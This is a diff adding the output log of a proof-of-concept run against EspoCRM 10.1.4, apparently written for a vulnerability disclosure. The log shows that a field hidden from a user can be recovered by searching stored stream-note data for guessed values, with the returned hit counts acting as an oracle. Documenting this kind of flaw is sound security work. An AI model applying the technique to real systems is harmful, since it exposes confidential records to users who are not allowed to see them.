@@ -1,0 +1,14 @@
+$ ./poc.sh http://127.0.0.1:9584 0d9503f3c09e3be3b    # EspoCRM 10.1.4
+== 1. The record itself: amount is not returned to ua
+  name: Stream Probe Deal | amount present: False
+== 2. Control: filtering opportunities on the hidden field is refused
+  HTTP 400  Forbidden attribute 'amount' in where.
+== 3. Control: the stream returns the update note with the values removed
+  Update note data: {"fields": [], "attributes": {"was": {}, "became": {}}}
+== 4. Search the stored note data for guesses of the amount
+  "amount":73  -> HTTP 200 total=1
+  "amount":74  -> HTTP 200 total=0
+  "amount":5  -> HTTP 200 total=1
+  "amount":6  -> HTTP 200 total=0
+  "amount":73000  -> HTTP 200 total=1
+  "amount":50000  -> HTTP 200 total=1
